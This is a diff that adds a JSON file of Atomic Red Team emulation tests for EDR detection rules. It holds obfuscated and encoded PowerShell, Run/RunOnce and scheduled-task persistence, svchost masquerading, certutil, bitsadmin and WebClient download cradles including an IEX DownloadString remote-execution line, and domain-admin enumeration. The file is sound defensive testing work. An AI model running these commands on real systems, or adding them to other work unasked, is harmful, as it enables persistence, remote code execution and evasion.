@@ -1,0 +1,194 @@
+{
+  "source": "https://github.com/redcanaryco/atomic-red-team",
+  "commit": "a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6",
+  "license": "MIT",
+  "tests": [
+    {
+      "set": "A",
+      "rule": "EDR-001",
+      "technique": "T1059.001",
+      "test": 10,
+      "name": "PowerShell Fileless Script Execution",
+      "guid": "fa050f5e-bc75-4230-af73-b6fd7852cd73",
+      "executor": "powershell",
+      "command": "# Encoded payload in next command is the following \"Set-Content -path \"$env:SystemRoot/Temp/art-marker.txt\" -value \"Hello from the Atomic Red Team\"\"\nreg.exe add \"HKEY_CURRENT_USER\\Software\\Classes\\AtomicRedTeam\" /v ART /t REG_SZ /d \"U2V0LUNvbnRlbnQgLXBhdGggIiRlbnY6U3lzdGVtUm9vdC9UZW1wL2FydC1tYXJrZXIudHh0IiAtdmFsdWUgIkhlbGxvIGZyb20gdGhlIEF0b21pYyBSZWQgVGVhbSI=\" /f\niex ([Text.Encoding]::ASCII.GetString([Convert]::FromBase64String((gp 'HKCU:\\Software\\Classes\\AtomicRedTeam').ART)))",
+      "cleanup": "Remove-Item -path C:\\Windows\\Temp\\art-marker.txt -Force -ErrorAction Ignore\nRemove-Item HKCU:\\Software\\Classes\\AtomicRedTeam -Force -ErrorAction Ignore"
+    },
+    {
+      "set": "A",
+      "rule": "EDR-001",
+      "technique": "T1059.001",
+      "test": 17,
+      "name": "PowerShell Command Execution",
+      "guid": "a538de64-1c74-46ed-aa60-b995ed302598",
+      "executor": "command_prompt",
+      "command": "powershell.exe -e  JgAgACgAZwBjAG0AIAAoACcAaQBlAHsAMAB9ACcAIAAtAGYAIAAnAHgAJwApACkAIAAoACIAVwByACIAKwAiAGkAdAAiACsAIgBlAC0ASAAiACsAIgBvAHMAdAAgACcASAAiACsAIgBlAGwAIgArACIAbABvACwAIABmAHIAIgArACIAbwBtACAAUAAiACsAIgBvAHcAIgArACIAZQByAFMAIgArACIAaAAiACsAIgBlAGwAbAAhACcAIgApAA==",
+      "cleanup": ""
+    },
+    {
+      "set": "A",
+      "rule": "EDR-002",
+      "technique": "T1547.001",
+      "test": 1,
+      "name": "Reg Key Run",
+      "guid": "e55be3fd-3521-4610-9d1a-e210e42dcf05",
+      "executor": "command_prompt",
+      "command": "REG ADD \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /V \"Atomic Red Team\" /t REG_SZ /F /D \"C:\\Path\\AtomicRedTeam.exe\"",
+      "cleanup": "REG DELETE \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /V \"Atomic Red Team\" /f >nul 2>&1"
+    },
+    {
+      "set": "A",
+      "rule": "EDR-002",
+      "technique": "T1547.001",
+      "test": 9,
+      "name": "SystemBC Malware-as-a-Service Registry",
+      "guid": "9dc7767b-30c1-4cc4-b999-50cab5e27891",
+      "executor": "powershell",
+      "command": "$RunKey = \"HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\"\nSet-ItemProperty -Path $RunKey -Name \"socks5_powershell\" -Value \"powershell.exe -windowstyle hidden -ExecutionPolicy Bypass -File\"",
+      "cleanup": "Remove-ItemProperty -Path HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run -Name \"socks5_powershell\" -Force -ErrorAction Ignore"
+    },
+    {
+      "set": "A",
+      "rule": "EDR-003",
+      "technique": "T1053.005",
+      "test": 4,
+      "name": "Powershell Cmdlet Scheduled Task",
+      "guid": "af9fd58f-c4ac-4bf2-a9ba-224b71ff25fd",
+      "executor": "powershell",
+      "command": "$Action = New-ScheduledTaskAction -Execute \"calc.exe\"\n$Trigger = New-ScheduledTaskTrigger -AtLogon\n$User = New-ScheduledTaskPrincipal -GroupId \"BUILTIN\\Administrators\" -RunLevel Highest\n$Set = New-ScheduledTaskSettingsSet\n$object = New-ScheduledTask -Action $Action -Principal $User -Trigger $Trigger -Settings $Set\nRegister-ScheduledTask AtomicTask -InputObject $object",
+      "cleanup": "Unregister-ScheduledTask -TaskName \"AtomicTask\" -confirm:$false >$null 2>&1"
+    },
+    {
+      "set": "A",
+      "rule": "EDR-003",
+      "technique": "T1053.005",
+      "test": 7,
+      "name": "Scheduled Task Executing Base64 Encoded Commands From Registry",
+      "guid": "e895677d-4f06-49ab-91b6-ae3742d0a2ba",
+      "executor": "command_prompt",
+      "command": "reg add HKCU\\SOFTWARE\\ATOMIC-T1053.005 /v test /t REG_SZ /d cGluZyAxMjcuMC4wLjE= /f\nschtasks.exe /Create /F /TN \"ATOMIC-T1053.005\" /TR \"cmd /c start /min \\\"\\\" powershell.exe -Command IEX([System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String((Get-ItemProperty -Path HKCU:\\\\SOFTWARE\\\\ATOMIC-T1053.005).test)))\" /sc daily /st 07:45",
+      "cleanup": "schtasks /delete /tn \"ATOMIC-T1053.005\" /F >nul 2>&1\nreg delete HKCU\\SOFTWARE\\ATOMIC-T1053.005 /F >nul 2>&1"
+    },
+    {
+      "set": "A",
+      "rule": "EDR-004",
+      "technique": "T1036.005",
+      "test": 2,
+      "name": "Masquerade as a built-in system executable",
+      "guid": "35eb8d16-9820-4423-a2a1-90c4f5edd9ca",
+      "executor": "powershell",
+      "command": "Add-Type -TypeDefinition @'\npublic class Test {\n    public static void Main(string[] args) {\n        System.Console.WriteLine(\"tweet, tweet\");\n    }\n}\n'@ -OutputAssembly \"$Env:windir\\Temp\\svchost.exe\"\n\nStart-Process -FilePath \"$Env:windir\\Temp\\svchost.exe\"",
+      "cleanup": "Remove-Item -Path \"$Env:windir\\Temp\\svchost.exe\" -ErrorAction Ignore"
+    },
+    {
+      "set": "A",
+      "rule": "EDR-004",
+      "technique": "T1036.005",
+      "test": 4,
+      "name": "WMIC masquerade as ncv.exe in temp directory",
+      "guid": "9ce7d442-9b1e-43a3-87ea-55038ce79aa2",
+      "executor": "powershell",
+      "command": "$dir = \"$env:TEMP\\T1036_005_test\"\n$source = \"$env:SystemRoot\\System32\\wbem\\wmic.exe\"\n$target = Join-Path $dir \"ncv.exe\"\nNew-Item -ItemType Directory -Force -Path $dir | Out-Null\nCopy-Item -Path $source -Destination $target -Force\nWrite-Host \"Running masqueraded binary: $target\"\n& $target os get Caption,Version",
+      "cleanup": "Remove-Item -Recurse -Force \"$env:TEMP\\T1036_005_test\" -ErrorAction SilentlyContinue"
+    },
+    {
+      "set": "A",
+      "rule": "EDR-005",
+      "technique": "T1105",
+      "test": 7,
+      "name": "certutil download (urlcache)",
+      "guid": "dd3b61dd-7bbc-48cd-ab51-49ad1a776df0",
+      "executor": "command_prompt",
+      "command": "cmd /c certutil -urlcache -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt Atomic-license.txt",
+      "cleanup": "del Atomic-license.txt >nul 2>&1"
+    },
+    {
+      "set": "A",
+      "rule": "EDR-005",
+      "technique": "T1105",
+      "test": 9,
+      "name": "Windows - BITSAdmin BITS Download",
+      "guid": "a1921cd3-9a2d-47d5-a891-f1d0f2a7a31b",
+      "executor": "command_prompt",
+      "command": "C:\\Windows\\System32\\bitsadmin.exe /transfer qcxjb7 /Priority HIGH https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt %temp%\\Atomic-license.txt",
+      "cleanup": "del %temp%\\Atomic-license.txt >nul 2>&1"
+    },
+    {
+      "set": "A",
+      "rule": "EDR-006",
+      "technique": "T1016",
+      "test": 4,
+      "name": "System Network Configuration Discovery (TrickBot Style)",
+      "guid": "dafaf052-5508-402d-bf77-51e0700c02e2",
+      "executor": "command_prompt",
+      "command": "ipconfig /all\nnet config workstation\nnet view /all /domain\nnltest /domain_trusts",
+      "cleanup": ""
+    },
+    {
+      "set": "A",
+      "rule": "EDR-006",
+      "technique": "T1087.001",
+      "test": 8,
+      "name": "Enumerate all accounts on Windows (Local)",
+      "guid": "80887bec-5a9b-4efc-a81d-f83eb2eb32ab",
+      "executor": "command_prompt",
+      "command": "net user\ndir c:\\Users\\\ncmdkey.exe /list\nnet localgroup \"Users\"\nnet localgroup",
+      "cleanup": ""
+    },
+    {
+      "set": "B",
+      "rule": "EDR-002",
+      "technique": "T1547.001",
+      "test": 3,
+      "name": "PowerShell Registry RunOnce",
+      "guid": "eb44f842-0457-4ddc-9b92-c4caa144ac42",
+      "executor": "powershell",
+      "command": "$RunOnceKey = \"HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce\"\nset-itemproperty $RunOnceKey \"NextRun\" 'powershell.exe \"IEX (New-Object Net.WebClient).DownloadString(`\"https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1547.001/src/Discovery.bat`\")\"'",
+      "cleanup": "Remove-ItemProperty -Path HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce -Name \"NextRun\" -Force -ErrorAction Ignore"
+    },
+    {
+      "set": "B",
+      "rule": "EDR-003",
+      "technique": "T1053.005",
+      "test": 2,
+      "name": "Scheduled task Local",
+      "guid": "42f53695-ad4a-4546-abb6-7d837f644a71",
+      "executor": "command_prompt",
+      "command": "SCHTASKS /Create /SC ONCE /TN spawn /TR C:\\windows\\system32\\cmd.exe /ST 20:10",
+      "cleanup": "SCHTASKS /Delete /TN spawn /F >nul 2>&1"
+    },
+    {
+      "set": "B",
+      "rule": "EDR-005",
+      "technique": "T1105",
+      "test": 10,
+      "name": "Windows - PowerShell Download",
+      "guid": "42dc4460-9aa6-45d3-b1a6-3955d34e1fe8",
+      "executor": "powershell",
+      "command": "(New-Object System.Net.WebClient).DownloadFile(\"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/LICENSE.txt\", \"$env:TEMP\\Atomic-license.txt\")",
+      "cleanup": "Remove-Item $env:TEMP\\Atomic-license.txt -Force -ErrorAction Ignore"
+    },
+    {
+      "set": "B",
+      "rule": "EDR-006",
+      "technique": "T1016",
+      "test": 1,
+      "name": "System Network Configuration Discovery on Windows",
+      "guid": "970ab6a1-0157-4f3f-9a73-ec4166754b23",
+      "executor": "command_prompt",
+      "command": "ipconfig /all\nnetsh interface show interface\narp -a\nnbtstat -n\nnet config",
+      "cleanup": ""
+    },
+    {
+      "set": "B",
+      "rule": "EDR-006",
+      "technique": "T1069.002",
+      "test": 1,
+      "name": "Basic Permission Groups Discovery Windows (Domain)",
+      "guid": "dd66d77d-8998-48c0-8024-df263dc2ce5d",
+      "executor": "command_prompt",
+      "command": "net localgroup\nnet group /domain\nnet group \"enterprise admins\" /domain\nnet group \"domain admins\" /domain",
+      "cleanup": ""
+    }
+  ]
+}
